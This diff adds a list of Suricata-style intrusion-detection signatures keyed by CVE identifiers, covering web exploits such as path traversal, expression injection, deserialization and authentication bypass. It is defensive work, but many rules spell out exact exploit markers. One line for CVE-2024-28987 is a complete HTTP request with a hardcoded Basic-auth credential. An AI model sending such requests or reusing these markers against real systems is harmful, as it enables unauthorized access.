@@ -1,0 +1,338 @@
+# Signs of attacks that training/cves.py can't find on its own, because the trick doesn't look like one.
+# Each line is a CVE and what has to be there, in the language of Suricata's rules.
+
+CVE-2010-0738   http.method; content:"HEAD"; http.uri; content:"/jmx-console/HtmlAdaptor"; nocase; content:"action="; nocase;
+CVE-2014-6287   http.uri.raw; content:"search="; nocase; content:"%00"; pcre:"/search=[^&]*%00\s*\{\./i";
+CVE-2015-1635   http.header; content:"Range|3a|"; nocase; content:"18446744073709551615"; fast_pattern;
+CVE-2016-3088   http.method; pcre:"/^(?:PUT|MOVE)$/"; http.uri; content:"/fileserver/"; startswith; fast_pattern;
+CVE-2017-12615  http.method; content:"PUT"; http.uri; content:".jsp"; nocase; fast_pattern; pcre:"/\.jspx?(?:\/|\x3a\x3a\$DATA|\s)$/i";
+CVE-2017-12617  http.method; content:"PUT"; http.uri; content:".jsp/"; nocase; endswith; fast_pattern;
+CVE-2017-12637  http.uri.raw; content:"/UIUtilJavaScriptJS"; nocase; fast_pattern; content:".."; distance:0;
+CVE-2017-15944  http.uri; content:"/esp/cms_changeDeviceContext.esp"; nocase; fast_pattern; content:"|7c|s."; distance:0;
+CVE-2017-17562  http.uri; content:"/cgi-bin/"; content:"LD_"; fast_pattern; distance:0; pcre:"/[?&]LD_(?:PRELOAD|DEBUG|LIBRARY_PATH)=/";
+CVE-2017-5521   http.uri; content:"/passwordrecovered.cgi?id="; nocase; fast_pattern;
+CVE-2017-7921   http.uri; content:"auth=YWRtaW46MTEK"; fast_pattern;
+CVE-2018-1000861 http.uri; content:"/descriptorByName/"; nocase; content:"/checkScript"; nocase; distance:0; fast_pattern;
+CVE-2018-14667  http.uri; content:"org.ajax4jsf.resource.UserResource/n/s/"; fast_pattern;
+CVE-2018-19410  http.uri; content:"/public/login.htm?file=/api/"; nocase; fast_pattern;
+CVE-2018-20062  http.uri; content:"invokefunction"; nocase; fast_pattern; content:"function="; nocase; distance:0; content:"vars["; nocase; distance:0;
+CVE-2019-10758  http.uri; content:"/checkValid"; http.request_body; content:"constructor"; fast_pattern; content:"process"; distance:0;
+CVE-2019-11043  http.uri.raw; content:".php/"; nocase; content:"%0a"; nocase; distance:0; within:200; fast_pattern;
+CVE-2019-11580  http.method; content:"POST"; http.uri; content:"/admin/uploadplugin.action"; nocase; fast_pattern;
+CVE-2019-1653   http.uri; content:"/cgi-bin/config.exp"; fast_pattern;
+CVE-2019-3929   http.uri; content:"/file_transfer.cgi"; http.request_body; content:"Pa_Note"; fast_pattern;
+CVE-2019-7609   http.uri; content:"/api/timelion/run"; http.request_body; content:"__proto__"; fast_pattern;
+CVE-2019-9978   http.uri; content:"swp_debug=load_options"; nocase; fast_pattern; content:"swp_url="; nocase;
+CVE-2020-10199  http.uri; content:"/service/rest/beta/repositories/"; fast_pattern; http.request_body; pcre:"/\$\\{1,4}\w?\{/";
+CVE-2020-15505  http.uri.raw; content:"/mifs/.|3b|/services/"; nocase; fast_pattern;
+CVE-2020-16846  http.uri; content:"/run"; http.request_body; content:"client=ssh"; content:"ssh_priv="; fast_pattern;
+CVE-2020-25078  http.uri; content:"/config/getuser?index="; nocase; fast_pattern;
+CVE-2020-25213  http.uri; content:"/wp-file-manager/lib/php/connector.minimal.php"; nocase; fast_pattern;
+CVE-2020-29583  http.uri; content:"username=zyfwp"; nocase; fast_pattern;
+CVE-2020-4427   http.uri; content:"/albatross/saml/idpSelection"; nocase; fast_pattern; content:"userName="; nocase; distance:0;
+CVE-2020-6207   http.method; content:"POST"; http.uri; content:"/EemAdminService/EemAdmin"; nocase; fast_pattern;
+CVE-2020-6287   http.method; content:"POST"; http.uri; content:"/CTCWebService/CTCWebServiceBean"; nocase; fast_pattern;
+CVE-2020-7796   http.uri; content:"/zimlet/com_zimbra_webex/httpPost.jsp"; nocase; fast_pattern; content:"companyId="; nocase; distance:0;
+CVE-2020-8657   http.uri; content:"/eonapi/createEonUser"; nocase; fast_pattern;
+CVE-2021-21311  http.request_body; url_decode; content:"auth[driver]="; nocase; fast_pattern; pcre:"/auth\[driver\]=(?:elastic|clickhouse)/i"; content:"auth[server]="; nocase;
+CVE-2021-21972  http.uri; content:"/ui/vropspluginui/rest/services/"; nocase; fast_pattern; pcre:"/\/services\/(?:uploadova|getstatus)/i";
+CVE-2021-21973  http.uri; content:"/ui/vropspluginui/rest/services/getvcdetails"; nocase; fast_pattern;
+CVE-2021-21975  http.method; content:"POST"; http.uri; content:"/casa/nodes/thumbprints"; nocase; fast_pattern;
+CVE-2021-21985  http.method; content:"POST"; http.uri; content:"/ui/h5-vsan/rest/proxy/service/"; nocase; fast_pattern;
+CVE-2021-22005  http.method; content:"POST"; http.uri; content:"/analytics/telemetry/ph/api/hyper/send?"; nocase; fast_pattern;
+CVE-2021-22054  http.uri; content:"/BlobHandler.ashx?"; nocase; fast_pattern; content:"url="; nocase; distance:0;
+CVE-2021-22175  http.uri; content:"/api/v4/ci/lint"; fast_pattern; http.request_body; content:"remote"; content:"http"; distance:0; within:20;
+CVE-2021-26855  http.cookie; content:"X-AnonResource-Backend="; nocase; fast_pattern;
+CVE-2021-26855  http.cookie; content:"X-BEResource="; nocase; fast_pattern; pcre:"/X-BEResource=[^\x3b]*\/[^\x3b]*~/i";
+CVE-2021-32030  http.uri; content:"/appGet.cgi"; http.cookie; content:"asus_token=|5c|0"; fast_pattern;
+CVE-2021-32648  http.uri; content:"/backend/auth/reset"; nocase; http.request_body; content:"|22|code|22|"; fast_pattern; pcre:"/\x22code\x22\s*\x3a\s*true/";
+CVE-2021-33044  http.uri; content:"/RPC2_Login"; nocase; http.request_body; content:"NetKeyboard"; fast_pattern;
+CVE-2021-33045  http.uri; content:"/RPC2_Login"; nocase; http.request_body; content:"Loopback"; fast_pattern;
+CVE-2021-33766  http.uri; content:"/ecp/"; nocase; http.cookie; content:"SecurityToken="; nocase; fast_pattern;
+CVE-2021-34473  http.uri; content:"/autodiscover/autodiscover.json?"; nocase; fast_pattern; pcre:"/autodiscover\.json\?[^\r\n]{0,200}@[^\r\n]{0,200}\/(?:owa|mapi|powershell|ews|ecp|oab)\//i";
+CVE-2021-35587  http.uri; content:"/oam/server/opensso/sessionservice"; nocase; fast_pattern;
+CVE-2021-38647  http.uri; content:"/wsman"; nocase; http.request_body; content:"SCX_OperatingSystem"; nocase; fast_pattern; http.header_names; content:!"|0d 0a|Authorization|0d 0a|"; nocase;
+CVE-2021-40438  http.uri; content:"unix:"; nocase; fast_pattern; content:"|7c|http"; nocase; distance:0;
+CVE-2021-40655  http.uri; content:"/getcfg.php"; nocase; http.request_body; content:"AUTHORIZED_GROUP=1%0a"; nocase; fast_pattern;
+CVE-2021-44077  http.uri; content:"/RestAPI/ImportTechnicians"; nocase; fast_pattern;
+CVE-2021-44515  http.uri; content:"/agentLogUploader"; nocase; fast_pattern; http.cookie; content:"STATE_COOKIE="; nocase; content:"_REQS"; distance:0;
+CVE-2021-44529  http.uri; content:"/client/index.php"; nocase; http.cookie; content:"ab=ab"; fast_pattern; content:"c="; distance:0;
+CVE-2022-0342   http.uri; content:"/cgi-bin/export-cgi"; fast_pattern; content:"startup-config.conf"; distance:0;
+CVE-2022-1388   http.uri; content:"/mgmt/"; startswith; http.header; content:"Connection|3a|"; nocase; pcre:"/^Connection\x3a[^\r\n]*X-F5-Auth-Token/mi"; http.header_names; content:"X-F5-Auth-Token"; nocase; fast_pattern;
+CVE-2022-22965  http.uri; content:"class.module.classLoader"; nocase; fast_pattern;
+CVE-2022-22965  http.request_body; url_decode; content:"class.module.classLoader"; nocase; fast_pattern;
+CVE-2022-23131  http.uri; content:"/index_sso.php"; nocase; http.cookie; content:"zbx_session=eyJzYW1sX2RhdGEi"; fast_pattern;
+CVE-2022-23134  http.uri; content:"/setup.php"; nocase; http.cookie; content:"zbx_session="; fast_pattern; pcre:"/zbx_session=eyJzZXNzaW9uaWQiOiJJTlZBTElE/";
+CVE-2022-24990  http.uri; content:"/module/api.php?mobile/webNasIPS"; nocase; fast_pattern;
+CVE-2022-26138  http.request_body; url_decode; content:"os_username=disabledsystemuser"; fast_pattern;
+CVE-2022-35405  http.uri; content:"/xmlrpc"; nocase; http.request_body; content:"serializable"; nocase; fast_pattern; content:"extensions"; nocase;
+CVE-2022-40684  http.uri; content:"/api/v2/"; startswith; http.header; content:"Forwarded|3a|"; nocase; fast_pattern; content:"127.0.0.1"; distance:0;
+CVE-2022-43939  http.uri; content:"/pentaho/api/"; nocase; fast_pattern; pcre:"/\/require(?:-cfg)?\.js(?:\?|$)/i";
+CVE-2023-20198  http.uri.raw; content:"%25"; pcre:"/%25(?:77|57)(?:e|%2565)(?:b|%2562)(?:u|%2575)(?:i|%2569)/i"; http.method; content:"POST";
+CVE-2023-22515  http.uri; content:"bootstrapStatusProvider.applicationConfig.setupComplete"; nocase; fast_pattern;
+CVE-2023-22515  http.method; content:"POST"; http.uri; content:"/setup/setupadministrator.action"; nocase; fast_pattern;
+CVE-2023-22518  http.uri; content:"/setup-restore"; nocase; fast_pattern; pcre:"/\/json\/setup-restore(?:-local|-progress)?\.action/i";
+CVE-2023-23752  http.uri; content:"/v1/"; content:"public=true"; fast_pattern; distance:0; pcre:"/^\/(?:[^?]*\/)?api\/(?:index\.php\/)?v1\/[^?]+\?[^\r\n]*public=true/i";
+CVE-2023-27351  http.uri; content:"/rpc/api/rest/"; nocase; content:"|3b|/keepalive"; nocase; distance:0; fast_pattern;
+CVE-2023-28432  http.method; content:"POST"; http.uri; content:"/minio/bootstrap/v1/verify"; fast_pattern;
+CVE-2023-28434  http.uri; content:"/.minio.sys/"; startswith; fast_pattern;
+CVE-2023-29298  http.uri.raw; content:"//CFIDE/"; nocase; fast_pattern;
+CVE-2023-38205  http.uri.raw; content:"..CFIDE/"; nocase; fast_pattern;
+CVE-2023-29357  http.uri; content:"/_api/"; nocase; http.header; content:"Bearer eyJhbGciOi"; nocase; fast_pattern; pcre:"/^Authorization\x3a\s*Bearer\s+eyJhbGciOi(?:JOb25lI|AibmU9uZ|AiTm9uZS|Jub25lI|AibmdubmU|AibmUb25l|AibmUub25|AiTk9OR|JOT05F|AibmO|AibmV|AibmF|Aibm9uZS)/mi";
+CVE-2023-35078  http.uri; content:"/mifs/aad/api/v2/"; nocase; fast_pattern;
+CVE-2023-35082  http.uri; content:"/mifs/asfV3/api/v2/"; nocase; fast_pattern;
+CVE-2023-36844  http.uri; content:"/webauth_operation.php"; nocase; http.request_body; content:"rs=do_upload"; fast_pattern;
+CVE-2023-36844  http.uri; content:"/webauth_operation.php"; nocase; fast_pattern; content:"PHPRC="; distance:0;
+CVE-2023-38035  http.uri; content:"/mics/services/MICSLogService"; nocase; fast_pattern;
+CVE-2023-41265  http.uri; content:"/resources/qmc/fonts/"; fast_pattern; pcre:"/\.ttf$/i"; http.header_names; content:"|0d 0a|Transfer-Encoding|0d 0a|"; nocase;
+CVE-2023-46747  http.uri; content:"/tmui/login.jsp"; nocase; fast_pattern; http.header; pcre:"/^Transfer-Encoding\x3a[^\r\n]*chunked\s*,\s*chunked/mi";
+CVE-2023-4966   http.uri; content:"/oauth/idp/.well-known/openid-configuration"; nocase; fast_pattern; http.host.raw; bsize:>2000;
+CVE-2023-49103  http.uri; content:"/tests/GetPhpInfo.php"; nocase; fast_pattern;
+CVE-2023-52163  http.uri; content:"/cgi_main.cgi"; nocase; http.request_body; content:"time_tzsetup.cgi"; fast_pattern;
+CVE-2023-7028   http.method; content:"POST"; http.uri; content:"/users/password"; http.request_body; url_decode; content:"user[email][]="; fast_pattern; content:"user[email][]="; distance:0;
+CVE-2024-0012   http.header; content:"X-PAN-AUTHCHECK|3a| off"; nocase; fast_pattern;
+CVE-2024-13159  http.uri; content:"/VulCore.asmx"; nocase; fast_pattern; http.request_body; content:"GetHashForWildcardRecursive"; pcre:"/<wildcard>\s*(?:\\\\|\/\/)/i";
+CVE-2024-13160  http.uri; content:"/VulCore.asmx"; nocase; fast_pattern; http.request_body; content:"GetHashForWildcard|20|"; pcre:"/<wildcard>\s*(?:\\\\|\/\/)/i";
+CVE-2024-13161  http.uri; content:"/VulCore.asmx"; nocase; fast_pattern; http.request_body; content:"GetHashForSingleFile"; pcre:"/<(?:filename|wildcard)>\s*(?:\\\\|\/\/)/i";
+CVE-2024-1709   http.uri; content:"/SetupWizard.aspx/"; nocase; fast_pattern;
+CVE-2024-20439  http.header; content:"Y3NsdS13aW5kb3dzLWNsaWVudD"; fast_pattern;
+CVE-2024-21893  http.uri; content:"/dana-ws/saml"; nocase; fast_pattern; http.request_body; content:"RetrievalMethod"; content:"URI="; distance:0;
+CVE-2024-25608  http.uri; content:"FORWARD_URL="; nocase; fast_pattern; content:"|ef bf bd|"; distance:0;
+CVE-2024-27198  http.uri; content:"jsp=/app/rest/"; nocase; fast_pattern; content:"|3b|.jsp"; nocase; distance:0;
+CVE-2024-28987  http.uri; content:"/helpdesk/WebObjects/Helpdesk.woa/ra/"; nocase; http.header; content:"aGVscGRlc2tJbnRlZ3JhdGlvblVzZXI6"; fast_pattern;
+CVE-2024-28987  try GET /helpdesk/WebObjects/Helpdesk.woa/ra/OrionTickets/ HTTP/1.1\r\nHost: a\r\nAuthorization: Basic aGVscGRlc2tJbnRlZ3JhdGlvblVzZXI6ZGV2LUM0RjgwMjVFNw==\r\n\r\n
+CVE-2024-3272   http.uri; content:"/nas_sharing.cgi"; nocase; fast_pattern; content:"user=messagebus"; nocase; distance:0;
+CVE-2024-3273   http.uri; content:"/nas_sharing.cgi"; nocase; fast_pattern; content:"cmd="; distance:0; content:"system="; nocase; distance:0;
+CVE-2024-32113  http.uri.raw; content:"/webtools/control/"; nocase; fast_pattern; pcre:"/\/control\/[^\r\n?]*(?:%2e|\.|\x3b)[^\r\n?]*\/ProgramExport/i";
+CVE-2024-38856  http.uri; content:"/webtools/control/"; nocase; pcre:"/\/control\/(?!ProgramExport)\w+\/ProgramExport/i"; http.request_body; content:"groovyProgram="; nocase; fast_pattern;
+CVE-2024-34102  http.request_body; content:"dataIsURL"; nocase; fast_pattern; content:"sourceData"; nocase;
+CVE-2024-38475  http.uri.raw; content:".1.1.1.1a-1.css"; nocase; fast_pattern; content:"%3f"; nocase;
+CVE-2024-4358   http.method; content:"POST"; http.uri; content:"/Startup/Register"; nocase; fast_pattern;
+CVE-2024-45195  http.uri; content:"/webtools/control/forgotPassword/"; nocase; fast_pattern; pcre:"/forgotPassword\/(?:xmldsdump|viewdatafile|ProgramExport)/i";
+CVE-2024-4879   http.uri; content:"jvar_page_title="; nocase; fast_pattern; content:"j:jelly"; nocase; distance:0;
+CVE-2024-4885   http.uri; content:"/NmAPI/RecurringReport"; nocase; fast_pattern; http.request_body; content:"TestRecurringReport"; nocase;
+CVE-2024-53704  http.uri; content:"/cgi-bin/sslvpnclient"; nocase; http.cookie; content:"swap=AAAAAAAAAAAAAAAA"; fast_pattern;
+CVE-2024-55591  http.uri; content:"local_access_token="; nocase; fast_pattern;
+CVE-2024-55956  http.uri; content:"/Synchronization"; nocase; http.header; content:"VLSync|3a|"; nocase; fast_pattern; http.request_body; content:"path="; nocase;
+CVE-2024-56145  http.uri; content:"--"; pcre:"/[?&]--(?:configPath|templatesPath)=/i"; content:"Path="; nocase; fast_pattern;
+CVE-2024-58136  http.request_body; content:"__class"; fast_pattern; pcre:"/\x22as\s+\w+\x22\s*\x3a\s*\{[^}]{0,300}\x22__class\x22/";
+CVE-2024-5910   http.uri; content:"/OS/startup/restore/restoreAdmin.php"; nocase; fast_pattern;
+CVE-2024-7593   http.method; content:"POST"; http.uri; content:"/apps/zxtm/wizard.fcgi"; nocase; fast_pattern; content:"error=1"; nocase; distance:0;
+CVE-2024-8963   http.uri.raw; content:"/client/index.php%3f.php/"; nocase; fast_pattern;
+CVE-2025-10035  http.uri; content:"/license/Unlicensed.xhtml/"; nocase; fast_pattern; content:"GARequestAction="; nocase; distance:0;
+CVE-2025-11953  http.method; content:"POST"; http.uri; content:"/open-url"; fast_pattern; http.request_body; pcre:"/\x22url\x22\s*\x3a\s*\x22(?!https?\x3a)/i";
+CVE-2025-12480  http.uri; content:"/management/admindatabase.aspx"; nocase; fast_pattern; http.host; content:"localhost";
+CVE-2025-14611  http.uri; content:"/storage/filesvr.dn?t=vghpI7EToZUDIZDdprSubL3mTZ2"; fast_pattern;
+CVE-2025-20281  http.uri; content:"/deployment-rpc/enableStrongSwanTunnel"; nocase; fast_pattern;
+CVE-2025-24016  http.request_body; content:"__unhandled_exc__"; fast_pattern;
+CVE-2025-25257  http.uri; content:"/api/fabric/"; fast_pattern; http.header; pcre:"/^Authorization\x3a\s*Bearer\s+[^\r\n]*['\x22\x3b]/mi";
+CVE-2025-29927  http.header; content:"X-Middleware-Subrequest|3a|"; nocase; fast_pattern; content:"middleware"; nocase; distance:0;
+CVE-2025-31161  http.uri; content:"/WebInterface/"; nocase; http.header; content:"AWS4-HMAC-SHA256"; nocase; fast_pattern; pcre:"/^Authorization\x3a\s*AWS4-HMAC-SHA256\s+Credential=[^\r\n\/]+\/\s*\r?$/mi";
+CVE-2025-31324  http.method; content:"POST"; http.uri; content:"/developmentserver/metadatauploader"; nocase; fast_pattern;
+CVE-2025-32432  http.uri; content:"actions/assets/generate-transform"; nocase; fast_pattern; http.request_body; content:"__class"; nocase;
+CVE-2025-34028  http.uri; content:"/commandcenter/deployWebpackage.do"; nocase; fast_pattern;
+CVE-2025-37164  http.uri; content:"/rest/id-pools/executeCommand"; nocase; fast_pattern;
+CVE-2025-47812  http.uri; content:"/loginok.html"; nocase; http.request_body; content:"username="; content:"%00"; distance:0; fast_pattern;
+CVE-2025-48703  http.method; content:"POST"; http.uri; content:"module=filemanager"; nocase; content:"acc=changePerm"; nocase; fast_pattern; http.request_body; content:"t_total"; pcre:"/t_total\x22\s+(?!0?[0-7]{3}\s)\S/";
+CVE-2025-48927  http.uri; content:"/management/heapdump"; nocase; fast_pattern;
+CVE-2025-49706  http.uri; content:"/ToolPane.aspx"; nocase; fast_pattern; http.referer; content:"/_layouts/SignOut.aspx"; nocase;
+CVE-2025-54236  http.method; content:"POST"; http.uri; content:"/customer/address_file/upload"; nocase; fast_pattern;
+CVE-2025-54249  http.uri; content:"/services/accesstoken/verify"; nocase; fast_pattern; http.request_body; content:"auth_url="; nocase;
+CVE-2025-5777   http.method; content:"POST"; http.uri; content:"/p/u/doAuthentication.do"; nocase; fast_pattern; http.request_body; content:"login"; startswith; content:!"="; bsize:<20;
+CVE-2025-61757  http.uri; content:"/iam/governance/"; nocase; fast_pattern; pcre:"/(?:\x3b\.wadl|\?wsdl)$/i";
+CVE-2025-61884  http.uri; content:"/configurator/UiServlet"; nocase; fast_pattern; http.request_body; url_decode; content:"return_url"; nocase; content:"http"; nocase; distance:0; within:20;
+CVE-2025-6205   http.uri; content:"/FlexNetMessageProcessor.svc"; nocase; fast_pattern; http.request_body; content:"&#"; content:"&#"; distance:0; within:10;
+CVE-2025-62593  http.method; content:"POST"; http.uri; content:"/api/jobs/"; http.request_body; content:"|22|entrypoint|22|"; fast_pattern;
+CVE-2026-102895 http.header; content:"X-GPUStack-Real-IP|3a|"; nocase; fast_pattern;
+CVE-2026-104935 http.header; content:"X-DSCGI-PATH|3a|"; nocase; fast_pattern;
+CVE-2026-105133 http.uri; content:"/obs/api/json/"; nocase; http.request_body; content:"FromServlet"; nocase; fast_pattern;
+CVE-2026-10520  http.uri; content:"/mics-config/handleMessage"; nocase; fast_pattern; http.request_body; url_decode; content:"commandexec"; nocase;
+CVE-2026-116606 http.uri; content:"/cgi-mod/index.cgi"; nocase; http.request_body; content:"new_password="; nocase; fast_pattern; content:"user="; nocase; content:!"old_password="; nocase;
+CVE-2026-129243 http.request_body; content:"service="; nocase; pcre:"/service=\x22\w+\/WFS\x22/i"; content:"StoredQuery"; nocase; fast_pattern;
+CVE-2026-129448 http.uri; content:"/roller-services/xmlrpc"; nocase; fast_pattern; http.request_body; content:"serializable"; nocase;
+CVE-2026-133469 http.uri; content:"/rest/v0/"; http.cookie; content:"authenticationToken=j:"; nocase; fast_pattern;
+CVE-2026-140097 http.uri; content:"/@id/__vite-browser-external:"; fast_pattern; content:"|60|"; distance:0;
+CVE-2026-1603   http.uri; content:"/RemoteControlAuth/api/Auth"; nocase; fast_pattern; http.request_body; content:"logintype"; nocase; pcre:"/\x22logintype\x22\s*\x3a\s*\x2264\x22/i";
+CVE-2026-20079  http.cookie; content:"CGISESSID=csm_processes"; nocase; fast_pattern;
+CVE-2026-20253  http.uri; content:"/splunkd/__raw/v1/postgres/recovery/"; nocase; fast_pattern;
+CVE-2026-23760  http.uri; content:"/api/v1/auth/force-reset-password"; nocase; fast_pattern; http.request_body; content:"IsSysAdmin"; nocase;
+CVE-2026-24423  http.uri; content:"/settings/sysadmin/connect-to-hub"; nocase; fast_pattern; http.request_body; content:"hubAddress"; nocase;
+CVE-2026-33017  http.uri; content:"/api/v1/build_public_tmp/"; nocase; fast_pattern; http.request_body; content:"template"; content:"code"; distance:0;
+CVE-2026-35616  http.header; content:"X-SSL-CLIENT-VERIFY|3a|"; nocase; fast_pattern; content:"SUCCESS"; nocase; distance:0; within:12;
+CVE-2026-39808  http.uri; content:"/job-detail/tracer-behavior"; nocase; fast_pattern; content:"jid="; nocase; distance:0; pcre:"/[?&]jid=[^&]*[|`\x3b$]/i";
+CVE-2026-40217  http.uri; content:"/guardrails/test_custom_code"; nocase; fast_pattern; http.request_body; content:"gi_"; pcre:"/gi_code|__globals__|co_code|\.mro\(/";
+CVE-2026-41940  http.header; content:"Basic cm9vdDp4DQpo"; fast_pattern;
+CVE-2026-42018  http.method; content:"POST"; http.uri; content:"/access/api/v1/aws/token/"; nocase; fast_pattern;
+CVE-2026-42271  http.uri; content:"/mcp-rest/test/"; nocase; fast_pattern; http.request_body; content:"stdio"; nocase; content:"command"; nocase;
+CVE-2026-45247  http.uri; content:"/cache_warmer/track"; nocase; http.cookie; content:"CacheWarmer=CacheWarmer"; nocase; fast_pattern;
+CVE-2026-48282  http.method; content:"POST"; http.uri; content:"/ide.cfm"; nocase; content:"ACTION=FILEIO"; nocase; distance:0; fast_pattern;
+CVE-2026-48356  http.uri; content:"/guest-carts/"; nocase; http.request_body; content:"base64_encoded_data"; nocase; fast_pattern; pcre:"/\x22name\x22\s*\x3a\s*\x22[^\x22]+\.(?:php\d?|phtml|phar)\x22/i";
+CVE-2026-48939  http.uri; content:"option=com_icagenda"; nocase; fast_pattern; http.request_body; content:"jform[attachment]"; nocase; content:"filename="; nocase; distance:0;
+CVE-2026-56290  http.uri; content:"option=com_pagebuilderck"; nocase; content:"task=browse.ajaxAddPicture"; nocase; fast_pattern;
+CVE-2026-56291  http.uri; content:"option=com_baforms"; nocase; content:"form.uploadAttachmentFile"; nocase; fast_pattern;
+CVE-2026-63030  http.request_body; content:"/batch/v1"; fast_pattern; content:"|22|path|22|"; pcre:"/\x22path\x22\s*\x3a\s*\x22\/{2,}\x22/"; http.uri; content:"/batch/v1";
+CVE-2026-72898  http.uri; content:"/api/session/reset_password"; nocase; fast_pattern; http.request_body; content:"user-id"; pcre:"/\x22user-id\x22\s*\x3a\s*\{/";
+CVE-2026-81578  http.uri; content:"/ConfigEditor/quickFindForm"; nocase; fast_pattern; content:"service=direct/"; nocase;
+CVE-2026-85706  http.uri.raw; content:"/repository/"; nocase; content:"file.path="; nocase; fast_pattern; distance:0; pcre:"/\/repository\/[^?]*%66iles|%2566iles|%46iles/i";
+CVE-2026-86934  http.header; content:"X-FMI-PE-ExtendedPrivilege|3a|"; nocase; fast_pattern;
+CVE-2026-88771  http.uri; content:"/nf/auth/doAuthentication.do"; nocase; http.request_body; url_decode; content:"pitboss PPE unexpectedly died"; nocase; fast_pattern;
+CVE-2026-90817  http.uri.raw; content:"__passthru="; nocase; fast_pattern; content:"%25"; distance:0;
+CVE-2026-9586   http.uri; content:"/pa"; http.request_body; content:"<PhoneIP>"; nocase; fast_pattern; pcre:"/<PhoneIP>[^<]*'/i";
+CVE-2026-96652  http.uri; content:"/player/timeline/subscribe"; nocase; fast_pattern; content:"protocol=http"; nocase; distance:0; pcre:"/[?&]protocol=https?\x3a/i";
+CVE-2026-96656  http.method; content:"PUT"; http.uri; content:"/:/prefs?"; content:"TranscoderH264Options="; nocase; fast_pattern;
+
+# Here the program found something, but not the right thing.
+
+CVE-2016-10033  http.uri; content:"/wp-login.php"; nocase; http.host.raw; content:"$|7b|"; fast_pattern;
+CVE-2019-2725   http.uri; pcre:"/^\/(?:_async|wls-wsat)\//i"; http.request_body; content:"WorkContext"; nocase; fast_pattern; pcre:"/<(?:java|void|class|object|array)\b/i";
+CVE-2020-12641  http.uri; content:"/installer/"; nocase; http.request_body; content:"_im_convert_path="; nocase; fast_pattern;
+CVE-2020-1956   http.uri; content:"/api/cubes/"; nocase; fast_pattern; pcre:"/\/cubes\/[^?]*[`\x3b|$]/";
+CVE-2020-26919  http.uri; content:"/login.htm"; nocase; http.request_body; content:"debugCmd="; nocase; fast_pattern;
+CVE-2021-31755  http.uri; content:"/goform/setmac"; nocase; fast_pattern; http.request_body; url_decode; pcre:"/(?:^|&)mac=(?![0-9a-f:-]{0,17}(?:&|$))/i";
+CVE-2022-37042  http.method; content:"POST"; http.uri; content:"/service/extension/backup/mboximport"; nocase; fast_pattern; content:"account-name="; nocase; distance:0;
+CVE-2023-34362  http.uri; content:"/moveitisapi/moveitisapi.dll"; nocase; http.header; content:"X-siLock-Transaction|3a| session_setvars"; nocase; fast_pattern;
+CVE-2023-42793  http.uri; content:"/app/rest/debug/processes"; nocase; fast_pattern; content:"exePath="; nocase; distance:0;
+CVE-2026-87902  http.uri; content:"pagename="; nocase; content:"%2E%2E%2F"; nocase; distance:0; fast_pattern;
+CVE-2017-1000486 http.uri; content:"/javax.faces.resource/dynamiccontent"; nocase; fast_pattern; http.request_body; content:"pfdrid="; nocase;
+CVE-2018-11776  http.uri; content:"|7b|"; pcre:"/^\/[^?]*[$%]\{[^?]*(?:#|@|\(|\*)[^?]*\}/";
+CVE-2020-17530  http.uri; content:"|7b|"; pcre:"/\?[^\r\n]*[$%]\{[^}\r\n]*(?:#\w+=|#context|#_member|#instance|@java|@org|getRuntime|\d{2,}\s*[*+]\s*\d{2,}|new\s+java)/";
+CVE-2020-17530  http.request_body; url_decode; content:"|7b|"; pcre:"/(?:^|&)[\w.\[\]-]+=[$%]\{[^}]*(?:#\w+=|#context|#_member|#instance|@java|@org|getRuntime|\d{2,}\s*[*+]\s*\d{2,}|new\s+java)/";
+CVE-2022-26134  http.uri; content:"$|7b|"; fast_pattern; pcre:"/^\/[^?]*\$\{[^?]*(?:@(?:java|org|com)|getRuntime|ScriptEngine|\.exec|#\w+=|forName|\(\#)/i";
+CVE-2012-1823   http.uri; pcre:"/\?[\s+]*-[a-z][\s+]?[^=\r\n]*(?:allow_url_include|auto_prepend_file|safe_mode|disable_functions)/i";
+CVE-2012-1823   http.uri; pcre:"/\.php\?[\s+]*-s$/i"; content:"?-s"; nocase; endswith; fast_pattern;
+CVE-2013-2251   http.uri; content:"|7b|"; pcre:"/[?&](?:redirect|action|redirectAction)\x3a[^\r\n]*[$%]\{/i";
+CVE-2014-6271   http.header; content:"|28 29 20 7b|"; fast_pattern; pcre:"/\x3a\s*\(\)\s*\{/";
+CVE-2014-6271   http.cookie; content:"|28 29 20 7b|"; fast_pattern;
+CVE-2016-3081   http.uri; content:"method:"; nocase; content:"#_memberAccess"; nocase; distance:0; fast_pattern;
+CVE-2017-5638   http.header; content:"Content-"; nocase; pcre:"/^Content-(?:Type|Disposition|Length)\x3a[^\r\n]*[%$]\{/mi";
+CVE-2017-9791   http.request_body; url_decode; content:"|7b|"; pcre:"/(?:^|&)\w+=%\{\s*\(?\s*#/";
+CVE-2017-9822   http.cookie; content:"DNNPersonalization="; nocase; fast_pattern; pcre:"/DNNPersonalization=[^\x3b]*(?:<|%3c)item[^\x3b]*type/i";
+CVE-2018-15811  http.cookie; content:"DNNPersonalization="; nocase; fast_pattern; pcre:"/DNNPersonalization=[^\x3b]*(?:<|%3c)item[^\x3b]*type/i";
+CVE-2018-18325  http.cookie; content:"DNNPersonalization="; nocase; fast_pattern; pcre:"/DNNPersonalization=[^\x3b]*(?:<|%3c)item[^\x3b]*type/i";
+CVE-2017-9841   http.uri; content:"/Util/PHP/eval-stdin.php"; nocase; fast_pattern; http.request_body; content:"<?";
+CVE-2018-7600   http.request_body; url_decode; content:"[#"; pcre:"/\[#(?:post_render|pre_render|lazy_builder|access_callback|markup)\]/i";
+CVE-2018-7600   http.uri; content:"#value"; nocase; fast_pattern; content:"element_parents="; nocase;
+CVE-2018-7602   http.uri; content:"[#"; pcre:"/\[#(?:post_render|pre_render|lazy_builder|access_callback|markup)\]/i";
+CVE-2018-7602   http.uri.raw; content:"%2523"; pcre:"/%2523(?:post_render|pre_render|lazy_builder|markup)/i";
+CVE-2019-3396   http.uri; content:"/rest/tinymce/1/macro/preview"; nocase; fast_pattern; http.request_body; content:"|22|_template|22|";
+CVE-2019-9874   http.uri; content:"/sitecore/"; nocase; http.request_body; content:"__CSRFTOKEN="; nocase; fast_pattern; content:"AAEAAAD"; distance:0;
+CVE-2021-41773  http.uri.raw; pcre:"/^\/[^?]*(?:\.%2e|%2e\.|%2e%2e)\/(?:\.|%2e){2}\//i"; content:"%2e"; nocase;
+CVE-2021-42013  http.uri.raw; content:"%%32%65"; nocase; fast_pattern;
+CVE-2021-42258  http.request_body; content:"txtID="; nocase; fast_pattern; pcre:"/(?:^|&)txtID=[^&]*(?:'|%27)/i"; content:"__VIEWSTATE="; nocase;
